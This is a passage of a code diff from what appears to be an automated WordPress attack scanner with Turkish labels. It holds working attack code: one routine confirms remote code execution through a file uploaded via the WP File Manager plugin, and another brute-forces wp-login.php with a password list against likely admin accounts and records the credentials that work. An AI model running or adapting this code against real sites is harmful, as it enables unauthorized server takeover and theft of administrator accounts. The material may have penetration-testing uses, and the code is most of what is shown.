+                              timeout=20, allow_redirects=False)
+            if rr and rr.text:
+                m = re.search(r'"(?:url|path)"\s*:\s*"([^"]+\.php)"', rr.text)
+                if m:
+                    p = m.group(1)
+                    full = p if p.startswith("http") else base + (p if p.startswith("/") else "/" + p)
+                    chk = http.request(full, timeout=12)
+                    if chk and marker in (chk.text or ""):
+                        bus.add_finding("WP File Manager dosya yukleme (RCE)", "Critical", full,
+                            detail="marker=" + marker, evidence=(chk.text or "")[:200],
+                            exploited=True, confidence="kesin", how="wp-file-manager upload",
+                            category="RCE", verification=["upload", "exec_output"])
+        except Exception: pass
+
+    def _brute(self, bus, http, base, wp):
+        if bus.data.get("authenticated"): return
+        users = [str(u) for u in (wp.get("users") or []) if u]
+        if not users:
+            users = ["admin", "administrator"]
+        url = base + "/wp-login.php"
+        tries = 0
+        for u in users[:3]:
+            for p in WP_PASSWORDS:
+                if getattr(bus, "stopping", None) and bus.stopping(): return
+                if tries >= 18: return
+                tries += 1
+                try:
+                    r = http.request(url, "POST",
+                        data={"log": u, "pwd": p, "wp-submit": "Log In",
+                              "redirect_to": base + "/wp-admin/", "testcookie": "1"},
+                        timeout=15, allow_redirects=True)
+                    if not r: continue
+                    ck = False
+                    try: ck = any(str(c.name).startswith("wordpress_logged_in") for c in (http._shared_cookies or []))
+                    except Exception: pass
+                    if ck or ("wp-admin" in (r.url or "")):
+                        bus.data["authenticated"] = True
+                        bus.data.setdefault("creds", []).append({"source": "wp-brute", "raw": {"USER": u, "PASSWORD": p}})
+                        bus.add_finding("WP admin girisi (brute)", "Critical", url,
+                            detail="%s:%s" % (u, p), evidence="wp-login.php",
+                            exploited=True, confidence="kesin", how="kibar brute",
+                            category="Auth", verification=["auth_success"])
+                        return
